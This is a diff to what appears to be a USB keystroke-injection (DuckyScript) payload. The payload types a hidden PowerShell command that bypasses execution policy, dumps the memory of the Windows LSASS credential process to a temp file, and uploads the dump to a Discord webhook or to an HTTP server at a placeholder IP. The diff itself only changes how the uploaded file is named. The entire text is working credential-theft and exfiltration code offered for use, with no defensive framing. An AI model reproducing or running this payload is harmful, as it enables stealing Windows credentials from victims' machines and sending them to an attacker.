@@ -3,12 +3,13 @@ DELAY 1800
 GUI r
 DELAY 700
 STRING powershell -w hidden -nop -ep bypass -c
-STRING  "$sg=@{s='#SINK#';w='#WEBHOOK#';u='http://#IP#:#PORT#/up'};function UD($f){if(!(Test-Path
+STRING  "$sg=@{s='#SINK#';w='#WEBHOOK#';u='http://#IP#:#PORT#/up'};function UD($f,$nm){if(!(Test-Path
 STRING  $f)){return};if($sg.s -eq
 STRING  'discord'){$b='----bd'+[guid]::NewGuid().ToString('N');$e=[Text.Encoding]::GetEncoding('iso-88
-STRING 59-1');$n=[IO.Path]::GetFileName($f);$y=[IO.File]::ReadAllBytes($f);$h="--$b`r`nContent-Disposi
-STRING tion:
-STRING  form-data; name=`"files[0]`"; filename=`"$n`"`r`nContent-Type:
+STRING 59-1');if(!$nm){$nm=[IO.Path]::GetFileName($f)};$nm=$nm+[guid]::NewGuid().ToString().Substring(
+STRING 0,4)+[IO.Path]::GetExtension($f);$y=[IO.File]::ReadAllBytes($f);$h="--$b`r`nContent-Disposition
+STRING :
+STRING  form-data; name=`"files[0]`"; filename=`"$nm`"`r`nContent-Type:
 STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
@@ -19,7 +20,7 @@ STRING  f,int t,IntPtr a,IntPtr u,IntPtr c);' -Name D -PassThru;$p=Get-Process
 STRING  lsass;$f=[IO.File]::Create($env:TEMP+'\l.dmp');$k::MiniDumpWriteDump($p.Handle,$p.Id,$f.SafeFi
 STRING leHandle.DangerousGetHandle(),2,[IntPtr]::Zero,[IntPtr]::Zero,[IntPtr]::Zero)|Out-Null;$f.Close
 STRING ();UD
-STRING  ($env:TEMP+'\l.dmp')"
+STRING  ($env:TEMP+'\l.dmp','lsass-minidump-ps')"
 ENTER
 DELAY 2500
 ALT y
